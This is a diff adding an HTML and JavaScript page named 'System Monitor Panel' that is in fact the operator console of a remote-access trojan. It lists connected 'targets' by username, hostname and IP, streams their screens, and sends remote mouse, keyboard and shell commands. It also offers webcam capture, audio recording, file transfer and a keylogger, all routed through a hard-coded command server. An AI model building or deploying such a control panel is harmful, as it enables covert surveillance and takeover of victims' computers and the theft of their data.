@@ -1,0 +1,1080 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Monitor Panel</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #0f0f23;
+            --secondary: #00ff41;
+            --accent: #ff00ff;
+            --dark: #0a0a0a;
+            --light: #1a1a2e;
+            --danger: #ff5555;
+            --warning: #ffaa00;
+            --success: #00ff88;
+        }
+
+        body {
+            background: var(--primary);
+            color: #00ff41;
+            font-family: 'Courier New', monospace;
+            overflow: hidden;
+            height: 100vh;
+        }
+
+        /* Терминальный эффект */
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                linear-gradient(rgba(15, 15, 35, 0.9), rgba(15, 15, 35, 0.9)),
+                repeating-linear-gradient(0deg, 
+                    transparent, 
+                    transparent 2px, 
+                    rgba(0, 255, 65, 0.05) 2px, 
+                    rgba(0, 255, 65, 0.05) 4px);
+            pointer-events: none;
+            z-index: 1000;
+        }
+
+        .container {
+            display: flex;
+            height: 100vh;
+            padding: 10px;
+            gap: 10px;
+        }
+
+        /* Сайдбар с целями */
+        .sidebar {
+            width: 300px;
+            background: rgba(10, 10, 10, 0.9);
+            border: 1px solid var(--secondary);
+            border-radius: 5px;
+            padding: 15px;
+            overflow-y: auto;
+            box-shadow: 0 0 20px rgba(0, 255, 65, 0.2);
+        }
+
+        .targets-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid var(--secondary);
+        }
+
+        .targets-header h3 {
+            font-size: 1.2em;
+            color: var(--secondary);
+            text-shadow: 0 0 10px currentColor;
+        }
+
+        .refresh-btn {
+            background: var(--light);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 5px 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            transition: all 0.3s;
+        }
+
+        .refresh-btn:hover {
+            background: var(--secondary);
+            color: var(--primary);
+        }
+
+        .target-list {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .target-item {
+            background: rgba(26, 26, 46, 0.8);
+            border: 1px solid rgba(0, 255, 65, 0.3);
+            border-radius: 5px;
+            padding: 12px;
+            cursor: pointer;
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .target-item:hover {
+            border-color: var(--secondary);
+            transform: translateX(5px);
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.3);
+        }
+
+        .target-item.active {
+            border-color: var(--secondary);
+            background: rgba(0, 255, 65, 0.1);
+            box-shadow: 0 0 20px rgba(0, 255, 65, 0.4);
+        }
+
+        .target-item::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 3px;
+            height: 100%;
+            background: var(--secondary);
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+
+        .target-item.active::before {
+            opacity: 1;
+        }
+
+        .target-name {
+            font-weight: bold;
+            color: var(--secondary);
+            margin-bottom: 5px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .target-id {
+            font-size: 0.8em;
+            color: #888;
+            font-family: monospace;
+            margin-bottom: 3px;
+        }
+
+        .target-info {
+            font-size: 0.85em;
+            color: #aaa;
+            margin-bottom: 2px;
+        }
+
+        .status-indicator {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            display: inline-block;
+            margin-right: 5px;
+        }
+
+        .status-online {
+            background: var(--success);
+            box-shadow: 0 0 10px var(--success);
+        }
+
+        .status-offline {
+            background: var(--danger);
+            box-shadow: 0 0 10px var(--danger);
+        }
+
+        /* Основная область */
+        .main-area {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        /* Панель статуса */
+        .status-bar {
+            background: rgba(10, 10, 10, 0.9);
+            border: 1px solid var(--secondary);
+            border-radius: 5px;
+            padding: 10px 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.2);
+        }
+
+        .status-group {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .status-item {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .status-label {
+            color: #888;
+        }
+
+        .status-value {
+            color: var(--secondary);
+            font-weight: bold;
+        }
+
+        /* Область экрана */
+        .screen-container {
+            flex: 1;
+            background: rgba(0, 0, 0, 0.8);
+            border: 1px solid var(--secondary);
+            border-radius: 5px;
+            overflow: hidden;
+            position: relative;
+            box-shadow: 0 0 20px rgba(0, 255, 65, 0.3);
+        }
+
+        .screen-header {
+            background: rgba(10, 10, 10, 0.95);
+            padding: 10px 15px;
+            border-bottom: 1px solid var(--secondary);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .screen-title {
+            color: var(--secondary);
+            font-size: 1.1em;
+            text-shadow: 0 0 10px currentColor;
+        }
+
+        .screen-controls {
+            display: flex;
+            gap: 10px;
+        }
+
+        .screen-btn {
+            background: rgba(26, 26, 46, 0.8);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 5px 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            transition: all 0.3s;
+            font-size: 0.9em;
+        }
+
+        .screen-btn:hover {
+            background: var(--secondary);
+            color: var(--primary);
+        }
+
+        .screen-view {
+            width: 100%;
+            height: calc(100% - 50px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+
+        #screenImage {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+            border: 1px solid rgba(0, 255, 65, 0.3);
+            box-shadow: 0 0 30px rgba(0, 0, 0, 0.7);
+            image-rendering: -webkit-optimize-contrast;
+            image-rendering: crisp-edges;
+        }
+
+        .screen-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            background: rgba(0, 0, 0, 0.7);
+            color: var(--secondary);
+            font-size: 1.2em;
+            text-shadow: 0 0 10px currentColor;
+        }
+
+        /* Панель управления */
+        .control-panel {
+            background: rgba(10, 10, 10, 0.9);
+            border: 1px solid var(--secondary);
+            border-radius: 5px;
+            padding: 15px;
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.2);
+        }
+
+        .control-tabs {
+            display: flex;
+            gap: 5px;
+            margin-bottom: 15px;
+            border-bottom: 1px solid rgba(0, 255, 65, 0.3);
+            padding-bottom: 5px;
+        }
+
+        .control-tab {
+            background: transparent;
+            color: #888;
+            border: none;
+            padding: 8px 15px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            border-radius: 3px 3px 0 0;
+            transition: all 0.3s;
+        }
+
+        .control-tab:hover {
+            color: var(--secondary);
+            background: rgba(0, 255, 65, 0.1);
+        }
+
+        .control-tab.active {
+            color: var(--secondary);
+            background: rgba(0, 255, 65, 0.2);
+            border-bottom: 2px solid var(--secondary);
+        }
+
+        .control-content {
+            display: none;
+        }
+
+        .control-content.active {
+            display: block;
+        }
+
+        /* Управление мышью */
+        .mouse-controls {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+        }
+
+        .mouse-btn {
+            background: rgba(26, 26, 46, 0.8);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            transition: all 0.3s;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .mouse-btn:hover {
+            background: var(--secondary);
+            color: var(--primary);
+            transform: translateY(-2px);
+        }
+
+        /* Управление клавиатурой */
+        .keyboard-controls {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 8px;
+        }
+
+        .key-btn {
+            background: rgba(26, 26, 46, 0.8);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            transition: all 0.3s;
+            text-align: center;
+        }
+
+        .key-btn:hover {
+            background: var(--secondary);
+            color: var(--primary);
+            transform: scale(0.95);
+        }
+
+        .key-btn.wide {
+            grid-column: span 2;
+        }
+
+        /* Системные команды */
+        .system-controls {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(120px, 1fr));
+            gap: 10px;
+        }
+
+        .system-btn {
+            background: rgba(26, 26, 46, 0.8);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-family: 'Courier New';
+            transition: all 0.3s;
+            text-align: center;
+        }
+
+        .system-btn:hover {
+            background: var(--secondary);
+            color: var(--primary);
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.5);
+        }
+
+        .system-btn.danger {
+            color: var(--danger);
+            border-color: var(--danger);
+        }
+
+        .system-btn.danger:hover {
+            background: var(--danger);
+            color: var(--primary);
+        }
+
+        /* Поле ввода текста */
+        .text-input-container {
+            margin-bottom: 15px;
+        }
+
+        .text-input-container label {
+            display: block;
+            margin-bottom: 5px;
+            color: #888;
+        }
+
+        .text-input {
+            width: 100%;
+            background: rgba(26, 26, 46, 0.8);
+            color: var(--secondary);
+            border: 1px solid var(--secondary);
+            padding: 10px;
+            border-radius: 3px;
+            font-family: 'Courier New';
+        }
+
+        .text-input:focus {
+            outline: none;
+            box-shadow: 0 0 10px rgba(0, 255, 65, 0.5);
+        }
+
+        /* Анимации */
+        @keyframes pulse {
+            0% { opacity: 0.3; }
+            50% { opacity: 1; }
+            100% { opacity: 0.3; }
+        }
+
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+
+        /* Скроллбар */
+        ::-webkit-scrollbar {
+            width: 8px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: rgba(10, 10, 10, 0.5);
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: var(--secondary);
+            border-radius: 4px;
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: #00cc33;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Сайдбар с целями -->
+        <div class="sidebar">
+            <div class="targets-header">
+                <h3>CONNECTED TARGETS</h3>
+                <button class="refresh-btn" id="refreshTargets">
+                    ⟳ REFRESH
+                </button>
+            </div>
+            <div class="target-list" id="targetList">
+                <!-- Цели будут загружены через JavaScript -->
+            </div>
+        </div>
+
+        <!-- Основная область -->
+        <div class="main-area">
+            <!-- Панель статуса -->
+            <div class="status-bar">
+                <div class="status-group">
+                    <div class="status-item">
+                        <span class="status-label">STATUS:</span>
+                        <span class="status-value" id="connectionStatus">NO TARGET</span>
+                    </div>
+                    <div class="status-item">
+                        <span class="status-label">FPS:</span>
+                        <span class="status-value" id="fpsCounter">0</span>
+                    </div>
+                    <div class="status-item">
+                        <span class="status-label">LATENCY:</span>
+                        <span class="status-value" id="latencyCounter">0ms</span>
+                    </div>
+                </div>
+                <div class="status-group">
+                    <div class="status-item">
+                        <span class="status-label">TARGET:</span>
+                        <span class="status-value" id="currentTargetName">NONE</span>
+                    </div>
+                    <div class="status-item">
+                        <span class="status-label">SCREEN:</span>
+                        <span class="status-value" id="screenSize">0x0</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Область экрана -->
+            <div class="screen-container">
+                <div class="screen-header">
+                    <div class="screen-title">
+                        REMOTE VIEWER - <span id="screenTargetName">NO TARGET SELECTED</span>
+                    </div>
+                    <div class="screen-controls">
+                        <button class="screen-btn" id="startStream">▶ START STREAM</button>
+                        <button class="screen-btn" id="stopStream">■ STOP STREAM</button>
+                        <button class="screen-btn" id="fullscreen">⛶ FULLSCREEN</button>
+                    </div>
+                </div>
+                <div class="screen-view">
+                    <img id="screenImage" src="" alt="Remote Screen">
+                    <div class="screen-overlay" id="screenOverlay">
+                        WAITING FOR STREAM...
+                    </div>
+                </div>
+            </div>
+
+            <!-- Панель управления -->
+            <div class="control-panel">
+                <div class="control-tabs">
+                    <button class="control-tab active" data-tab="mouse">MOUSE CONTROL</button>
+                    <button class="control-tab" data-tab="keyboard">KEYBOARD</button>
+                    <button class="control-tab" data-tab="system">SYSTEM COMMANDS</button>
+                    <button class="control-tab" data-tab="advanced">ADVANCED</button>
+                </div>
+
+                <!-- Управление мышью -->
+                <div class="control-content active" id="mouseTab">
+                    <div class="mouse-controls">
+                        <button class="mouse-btn" data-action="click" data-button="left">
+                            <span>LEFT CLICK</span>
+                            <small>Primary click</small>
+                        </button>
+                        <button class="mouse-btn" data-action="click" data-button="right">
+                            <span>RIGHT CLICK</span>
+                            <small>Context menu</small>
+                        </button>
+                        <button class="mouse-btn" data-action="click" data-button="middle">
+                            <span>MIDDLE CLICK</span>
+                            <small>Scroll wheel</small>
+                        </button>
+                        <button class="mouse-btn" data-action="scroll" data-direction="up">
+                            <span>SCROLL UP</span>
+                            <small>Move up</small>
+                        </button>
+                        <button class="mouse-btn" data-action="scroll" data-direction="down">
+                            <span>SCROLL DOWN</span>
+                            <small>Move down</small>
+                        </button>
+                        <button class="mouse-btn" data-action="drag" data-mode="start">
+                            <span>START DRAG</span>
+                            <small>Hold and move</small>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- Управление клавиатурой -->
+                <div class="control-content" id="keyboardTab">
+                    <div class="text-input-container">
+                        <label for="textInput">TYPE TEXT:</label>
+                        <input type="text" id="textInput" class="text-input" placeholder="Enter text to type...">
+                    </div>
+                    <div class="keyboard-controls">
+                        <button class="key-btn" data-key="enter">ENTER</button>
+                        <button class="key-btn" data-key="tab">TAB</button>
+                        <button class="key-btn" data-key="escape">ESC</button>
+                        <button class="key-btn" data-key="backspace">BACKSPACE</button>
+                        <button class="key-btn wide" data-key="win">WINDOWS</button>
+                        <button class="key-btn wide" data-key="alt">ALT</button>
+                        <button class="key-btn wide" data-key="ctrl">CTRL</button>
+                        <button class="key-btn wide" data-key="shift">SHIFT</button>
+                        <button class="key-btn" data-key="f5">F5</button>
+                        <button class="key-btn" data-key="f11">F11</button>
+                        <button class="key-btn" data-key="printscreen">PRINT SCR</button>
+                        <button class="key-btn" data-key="delete">DELETE</button>
+                    </div>
+                </div>
+
+                <!-- Системные команды -->
+                <div class="control-content" id="systemTab">
+                    <div class="system-controls">
+                        <button class="system-btn" data-command="lock">🔒 LOCK PC</button>
+                        <button class="system-btn" data-command="logoff">🚪 LOG OFF</button>
+                        <button class="system-btn" data-command="sleep">💤 SLEEP</button>
+                        <button class="system-btn" data-command="hibernate">🌙 HIBERNATE</button>
+                        <button class="system-btn" data-command="cmd">⌨ CMD</button>
+                        <button class="system-btn" data-command="powershell">💻 POWERSHELL</button>
+                        <button class="system-btn" data-command="taskmgr">📊 TASK MANAGER</button>
+                        <button class="system-btn" data-command="explorer">📁 EXPLORER</button>
+                        <button class="system-btn danger" data-command="shutdown">⏻ SHUTDOWN</button>
+                        <button class="system-btn danger" data-command="restart">↻ RESTART</button>
+                        <button class="system-btn" data-command="mute">🔇 MUTE</button>
+                        <button class="system-btn" data-command="volume_up">🔈 VOLUME +</button>
+                        <button class="system-btn" data-command="volume_down">🔉 VOLUME -</button>
+                    </div>
+                </div>
+
+                <!-- Расширенные команды -->
+                <div class="control-content" id="advancedTab">
+                    <div class="system-controls">
+                        <button class="system-btn" data-command="screenshot">📸 CAPTURE SCREEN</button>
+                        <button class="system-btn" data-command="webcam">📷 CAPTURE WEBCAM</button>
+                        <button class="system-btn" data-command="audio">🎤 RECORD AUDIO</button>
+                        <button class="system-btn" data-command="processes">📋 LIST PROCESSES</button>
+                        <button class="system-btn" data-command="files">📂 BROWSE FILES</button>
+                        <button class="system-btn" data-command="download">📥 DOWNLOAD FILE</button>
+                        <button class="system-btn" data-command="upload">📤 UPLOAD FILE</button>
+                        <button class="system-btn" data-command="keylogger">⌨ START KEYLOGGER</button>
+                        <button class="system-btn danger" data-command="uninstall">🗑 UNINSTALL CLIENT</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Основная конфигурация
+        const CONFIG = {
+            SERVER_URL: 'https://shamancon.netlify.app',
+            SCREEN_FPS: 15,
+            REFRESH_INTERVAL: 5000,
+            MAX_RETRIES: 3
+        };
+
+        // Глобальные переменные
+        let currentTarget = null;
+        let screenInterval = null;
+        let lastScreenTime = 0;
+        let isStreaming = false;
+        let mouseX = 0.5;
+        let mouseY = 0.5;
+        let isDragging = false;
+
+        // Инициализация
+        document.addEventListener('DOMContentLoaded', function() {
+            initEventListeners();
+            loadTargets();
+            updateStatus();
+        });
+
+        // Инициализация обработчиков событий
+        function initEventListeners() {
+            // Обновление целей
+            document.getElementById('refreshTargets').addEventListener('click', loadTargets);
+
+            // Управление потоком
+            document.getElementById('startStream').addEventListener('click', startScreenStream);
+            document.getElementById('stopStream').addEventListener('click', stopScreenStream);
+            document.getElementById('fullscreen').addEventListener('click', toggleFullscreen);
+
+            // Вкладки управления
+            document.querySelectorAll('.control-tab').forEach(tab => {
+                tab.addEventListener('click', function() {
+                    document.querySelectorAll('.control-tab').forEach(t => t.classList.remove('active'));
+                    document.querySelectorAll('.control-content').forEach(c => c.classList.remove('active'));
+                    
+                    this.classList.add('active');
+                    document.getElementById(this.dataset.tab + 'Tab').classList.add('active');
+                });
+            });
+
+            // Управление мышью
+            document.querySelectorAll('.mouse-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    if (!currentTarget) return;
+                    
+                    const action = this.dataset.action;
+                    const button = this.dataset.button;
+                    const direction = this.dataset.direction;
+                    
+                    sendMouseCommand(action, button, direction);
+                });
+            });
+
+            // Управление клавиатурой
+            document.querySelectorAll('.key-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    if (!currentTarget) return;
+                    sendKeyCommand(this.dataset.key);
+                });
+            });
+
+            document.getElementById('textInput').addEventListener('keypress', function(e) {
+                if (e.key === 'Enter' && currentTarget) {
+                    sendTextCommand(this.value);
+                    this.value = '';
+                }
+            });
+
+            // Системные команды
+            document.querySelectorAll('.system-btn').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    if (!currentTarget) return;
+                    sendSystemCommand(this.dataset.command);
+                });
+            });
+
+            // Обработка кликов по экрану
+            document.getElementById('screenImage').addEventListener('click', function(e) {
+                if (!currentTarget) return;
+                
+                const rect = this.getBoundingClientRect();
+                const x = (e.clientX - rect.left) / rect.width;
+                const y = (e.clientY - rect.top) / rect.height;
+                
+                sendMouseCommand('click', 'left', null, x, y);
+            });
+
+            // Обработка движения мыши по экрану
+            document.getElementById('screenImage').addEventListener('mousemove', function(e) {
+                if (!currentTarget || !isDragging) return;
+                
+                const rect = this.getBoundingClientRect();
+                const x = (e.clientX - rect.left) / rect.width;
+                const y = (e.clientY - rect.top) / rect.height;
+                
+                sendMouseCommand('move', null, null, x, y);
+            });
+
+            // Автообновление целей
+            setInterval(loadTargets, CONFIG.REFRESH_INTERVAL);
+        }
+
+        // Загрузка списка целей
+        async function loadTargets() {
+            try {
+                const response = await fetch(`${CONFIG.SERVER_URL}/api/targets`);
+                const targets = await response.json();
+                
+                displayTargets(targets);
+                updateStatus();
+            } catch (error) {
+                console.error('Failed to load targets:', error);
+            }
+        }
+
+        // Отображение списка целей
+        function displayTargets(targets) {
+            const targetList = document.getElementById('targetList');
+            targetList.innerHTML = '';
+            
+            if (targets.length === 0) {
+                targetList.innerHTML = '<div class="target-item">No targets connected</div>';
+                return;
+            }
+            
+            targets.forEach(target => {
+                const targetItem = document.createElement('div');
+                targetItem.className = 'target-item';
+                if (currentTarget && currentTarget.id === target.id) {
+                    targetItem.classList.add('active');
+                }
+                
+                targetItem.innerHTML = `
+                    <div class="target-name">
+                        <span class="status-indicator ${target.online ? 'status-online' : 'status-offline'}"></span>
+                        ${target.username}@${target.hostname}
+                    </div>
+                    <div class="target-id">${target.id}</div>
+                    <div class="target-info">OS: ${target.os || 'Unknown'}</div>
+                    <div class="target-info">IP: ${target.ip || 'Unknown'}</div>
+                    <div class="target-info">CPU: ${target.cpu_cores || '?'} cores</div>
+                    <div class="target-info">RAM: ${target.ram_gb || '?'} GB</div>
+                `;
+                
+                targetItem.addEventListener('click', () => {
+                    selectTarget(target);
+                });
+                
+                targetList.appendChild(targetItem);
+            });
+        }
+
+        // Выбор цели
+        function selectTarget(target) {
+            currentTarget = target;
+            
+            // Обновление UI
+            document.querySelectorAll('.target-item').forEach(item => {
+                item.classList.remove('active');
+            });
+            event.target.closest('.target-item').classList.add('active');
+            
+            // Обновление статуса
+            document.getElementById('currentTargetName').textContent = 
+                `${target.username}@${target.hostname}`;
+            document.getElementById('screenTargetName').textContent = 
+                `${target.username}@${target.hostname}`;
+            
+            // Остановка текущего потока и запуск нового
+            stopScreenStream();
+            setTimeout(startScreenStream, 1000);
+            
+            updateStatus();
+        }
+
+        // Обновление статуса
+        function updateStatus() {
+            const statusEl = document.getElementById('connectionStatus');
+            
+            if (!currentTarget) {
+                statusEl.textContent = 'NO TARGET';
+                statusEl.style.color = '#ffaa00';
+                return;
+            }
+            
+            if (currentTarget.online) {
+                statusEl.textContent = 'CONNECTED';
+                statusEl.style.color = '#00ff88';
+            } else {
+                statusEl.textContent = 'OFFLINE';
+                statusEl.style.color = '#ff5555';
+            }
+        }
+
+        // Запуск потока экрана
+        function startScreenStream() {
+            if (!currentTarget || isStreaming) return;
+            
+            isStreaming = true;
+            document.getElementById('screenOverlay').style.display = 'none';
+            
+            // Первый запрос
+            updateScreen();
+            
+            // Запуск интервала
+            screenInterval = setInterval(updateScreen, 1000 / CONFIG.SCREEN_FPS);
+        }
+
+        // Остановка потока
+        function stopScreenStream() {
+            isStreaming = false;
+            if (screenInterval) {
+                clearInterval(screenInterval);
+                screenInterval = null;
+            }
+            document.getElementById('screenOverlay').style.display = 'flex';
+            document.getElementById('screenOverlay').textContent = 'STREAM STOPPED';
+        }
+
+        // Обновление экрана
+        async function updateScreen() {
+            if (!currentTarget || !isStreaming) return;
+            
+            const startTime = performance.now();
+            
+            try {
+                const response = await fetch(`${CONFIG.SERVER_URL}/api/screen/${currentTarget.id}`);
+                
+                if (response.status === 200) {
+                    const data = await response.json();
+                    
+                    if (data.screen) {
+                        const img = document.getElementById('screenImage');
+                        img.src = 'data:image/jpeg;base64,' + data.screen;
+                        
+                        // Обновление информации о размере
+                        img.onload = function() {
+                            document.getElementById('screenSize').textContent = 
+                                `${this.naturalWidth}x${this.naturalHeight}`;
+                        };
+                        
+                        // Обновление FPS
+                        const now = Date.now();
+                        if (lastScreenTime > 0) {
+                            const fps = Math.round(1000 / (now - lastScreenTime));
+                            document.getElementById('fpsCounter').textContent = fps;
+                        }
+                        lastScreenTime = now;
+                        
+                        // Обновление latency
+                        const latency = Math.round(performance.now() - startTime);
+                        document.getElementById('latencyCounter').textContent = `${latency}ms`;
+                        
+                        updateStatus();
+                        return;
+                    }
+                }
+            } catch (error) {
+                console.error('Screen update failed:', error);
+            }
+            
+            // Если произошла ошибка
+            document.getElementById('connectionStatus').textContent = 'ERROR';
+            document.getElementById('connectionStatus').style.color = '#ff5555';
+        }
+
+        // Отправка команды мыши
+        async function sendMouseCommand(action, button, direction, x, y) {
+            if (!currentTarget) return;
+            
+            const command = {
+                type: 'mouse',
+                data: {
+                    action: action,
+                    button: button,
+                    direction: direction,
+                    x: x || mouseX,
+                    y: y || mouseY
+                }
+            };
+            
+            await sendCommand(command);
+            
+            if (x !== undefined) mouseX = x;
+            if (y !== undefined) mouseY = y;
+        }
+
+        // Отправка клавиатурной команды
+        async function sendKeyCommand(key) {
+            if (!currentTarget) return;
+            
+            const command = {
+                type: 'keyboard',
+                data: {
+                    action: 'press',
+                    key: key
+                }
+            };
+            
+            await sendCommand(command);
+        }
+
+        // Отправка текстовой команды
+        async function sendTextCommand(text) {
+            if (!currentTarget || !text) return;
+            
+            const command = {
+                type: 'keyboard',
+                data: {
+                    action: 'type',
+                    text: text
+                }
+            };
+            
+            await sendCommand(command);
+        }
+
+        // Отправка системной команды
+        async function sendSystemCommand(cmd) {
+            if (!currentTarget) return;
+            
+            // Подтверждение для опасных команд
+            const dangerous = ['shutdown', 'restart', 'uninstall'];
+            if (dangerous.includes(cmd)) {
+                if (!confirm(`Are you sure you want to ${cmd.toUpperCase()} the target?`)) {
+                    return;
+                }
+            }
+            
+            const command = {
+                type: 'system',
+                data: {
+                    command: cmd
+                }
+            };
+            
+            await sendCommand(command);
+        }
+
+        // Отправка команды на сервер
+        async function sendCommand(command) {
+            try {
+                const response = await fetch(`${CONFIG.SERVER_URL}/api/send-command`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        target_id: currentTarget.id,
+                        command: command
+                    })
+                });
+                
+                return await response.json();
+            } catch (error) {
+                console.error('Command failed:', error);
+                return null;
+            }
+        }
+
+        // Полноэкранный режим
+        function toggleFullscreen() {
+            const elem = document.querySelector('.screen-container');
+            
+            if (!document.fullscreenElement) {
+                elem.requestFullscreen().catch(err => {
+                    console.error(`Error attempting to enable fullscreen: ${err.message}`);
+                });
+            } else {
+                document.exitFullscreen();
+            }
+        }
+
+        // Горячие клавиши
+        document.addEventListener('keydown', function(e) {
+            if (!currentTarget) return;
+            
+            // Ctrl+Alt+ комбинации
+            if (e.ctrlKey && e.altKey) {
+                switch(e.key) {
+                    case '1': selectTargetByIndex(0); break;
+                    case '2': selectTargetByIndex(1); break;
+                    case '3': selectTargetByIndex(2); break;
+                    case 's': startScreenStream(); break;
+                    case 'q': stopScreenStream(); break;
+                    case 'f': toggleFullscreen(); break;
+                }
+            }
+        });
+
+        function selectTargetByIndex(index) {
+            const targets = document.querySelectorAll('.target-item');
+            if (index < targets.length) {
+                targets[index].click();
+            }
+        }
+
+        // Автозапуск потока при выборе цели
+        let autoStartTimer = null;
+        document.addEventListener('click', function(e) {
+            if (e.target.closest('.target-item')) {
+                if (autoStartTimer) clearTimeout(autoStartTimer);
+                autoStartTimer = setTimeout(startScreenStream, 500);
+            }
+        });
+    </script>
+</body>
+</html>
